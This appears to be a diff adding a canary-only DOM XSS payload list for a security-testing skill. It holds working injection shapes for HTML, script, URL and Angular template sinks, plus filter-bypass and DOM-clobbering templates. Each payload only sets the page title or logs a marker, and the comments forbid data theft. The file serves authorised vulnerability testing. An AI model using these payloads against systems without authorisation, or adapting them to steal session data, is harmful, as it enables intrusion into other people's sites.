@@ -1,0 +1,92 @@
+# DOM XSS canary payloads — Humus skill 04d-xss-dom
+#
+# Canary-only proof. Replace __CANARY__ with one unique token per surface:
+#   cbbx + 10 hex chars (e.g. cbbx9f3a2b1c4d), generated fresh for that
+# surface and never reused. The token is a unique random alphanumeric
+# string, 8+ chars, with no English words and no protocol keywords.
+# A hit is ONLY one of these, in the operator's OWN Playwright session:
+#   - document.title becomes the token, or
+#   - the console marker HUMUS-XSS-__CANARY__ appears, or
+#   - the hooked window.__cbbx sink fires with that marker, or
+#   - a dialog carries that marker.
+# A payload that is only reflected into the DOM without executing is
+# POSSIBLE, never a finding alone.
+# NEVER use these to read document.cookie, localStorage, sessionStorage,
+# tokens, or any other user's data. NEVER add fetch()/Image()/WebSocket
+# exfiltration to a payload. If a sink needs a different shape, adapt the
+# marker, not the goal: the payload must only prove execution in your session.
+#
+# One payload per line; lines starting with # are comments. Use exactly one
+# line per traced source, in dm.4, at the bounded rate in SKILL.md.
+# Fragment keys are first-class injection points: use --source fragment
+# --param <key> in dm.4 for a location.hash:<key> trace.
+# Shapes below are adapted to canary form from public XSS lists
+# (Levels 1-3); cookie/external-callback forms were dropped, not converted.
+# --- HTML-context sinks: innerHTML / outerHTML / document.write /
+# --- insertAdjacentHTML / dangerouslySetInnerHTML / v-html
+<img src=x onerror="document.title='__CANARY__'">
+<svg onload="document.title='__CANARY__'">
+<svg onload="console.log('HUMUS-XSS-__CANARY__')">
+<img src=x onerror="window.__cbbx&&window.__cbbx('HUMUS-XSS-__CANARY__')">
+<details open ontoggle="document.title='__CANARY__'">
+<input autofocus onfocus="document.title='__CANARY__'">
+"><svg onload="document.title='__CANARY__'">
+<audio src=x onerror="document.title='__CANARY__'">
+<video src=x onerror="document.title='__CANARY__'">
+<body onload="document.title='__CANARY__'">
+<style><img src="</style><img src=x onerror="document.title='__CANARY__'">
+<style>@keyframes x{}</style><tt style="animation-name:x" onanimationend="document.title='__CANARY__'"></tt>
+# --- Script-context sinks: eval / Function / string setTimeout
+# --- (only when dm.3 traced a source into one of these; the value is
+# --- delivered through the traced source, e.g. location.hash, not typed
+# --- into the page by hand)
+__CANARY__-marker-via-eval
+document.title='__CANARY__'
+';document.title='__CANARY__';//
+";document.title='__CANARY__';//
+</script><script>document.title='__CANARY__'</script>
+</title><script>document.title='__CANARY__'</script>
+# --- Double-encoded: only when the app decodes the source twice.
+%253Cscript%253Edocument.title='__CANARY__'%253C%252Fscript%253E
+# --- URL sinks: location / href assignment fed by a traced source
+javascript:document.title='__CANARY__'
+<iframe src="javascript:document.title='__CANARY__'"></iframe>
+# --- Anchor: click the link in your own session (entity-encoded tab).
+<a href="jav&#x09;ascript:document.title='__CANARY__'">x</a>
+# --- Plain-text probe: confirms the source reaches the sink as text
+# --- (no execution). If this renders as markup, the sink is HTML-capable
+# --- and the canary above is the next step; if it renders as text, stop.
+__CANARY__-plaintext
+# --- Angular template injection: only when dm.3 traced a value into an
+# --- Angular {{ }} binding. The constructor.constructor shape executes
+# --- through the template compiler, not through a DOM sink.
+# --- Detection probe first (legacy AngularJS <1.6 only): if {{7*7}}
+# --- renders as 49, the value is evaluated as an expression.
+{{7*7}}
+{{constructor.constructor('document.title=\'__CANARY__\'')()}}
+# --- No-quotes sandbox escape (use only when $eval is unavailable AND
+# --- string literals are disallowed). CODES = comma-separated char codes
+# --- of the canary JS document.title='cbbx<10 hex>' for THIS token only;
+# --- compute fresh per token, e.g.:
+# --- python3 -c "print(','.join(str(ord(c)) for c in \"document.title='TOKEN'\"))"
+# --- then substitute CODES below. The prober does not substitute __CODES__,
+# --- so this template is a comment, not a live line.
+# --- 1&toString().constructor.prototype.charAt=[].join;[1]|orderBy:toString().constructor.fromCharCode(__CODES__)=1
+# --- JSON-in-script (SSR bootstrap / hydration / JSON-LD): only when dm.3
+# --- traced attacker-influenced data into an inline <script> block without
+# --- <\u003c> neutralization. JSON.stringify alone does not stop breakout.
+{"x":"</script><script>document.title='__CANARY__'</script>"}
+# --- DOM clobbering is target-specific (it needs a named global the app
+# --- reads, e.g. window.config). There is no generic clobber line: copy
+# --- one template below, replace __NAME__ with the traced global name
+# --- from dm.3, and use it as a one-off line. The prober does not
+# --- substitute __NAME__ — these templates are comments, not live lines.
+# --- Basic override (the anchor href is the value's toString()):
+# --- <a id="__NAME__" href="javascript:document.title='__CANARY__'">
+# --- Nested property via form + input name (config.url):
+# --- <form id="__NAME__"><input name="url" value="javascript:document.title='__CANARY__'"></form>
+# --- Nested-form variant (an <img> inside the second form executes):
+# --- <form id="__NAME__"></form><form id="__NAME__"><img src=x onerror="document.title='__CANARY__'"></form>
+# --- Filter/shadow variant (input named after a DOM property the app
+# --- traverses, e.g. attributes):
+# --- <form id="__NAME__"><input name="attributes"></form>
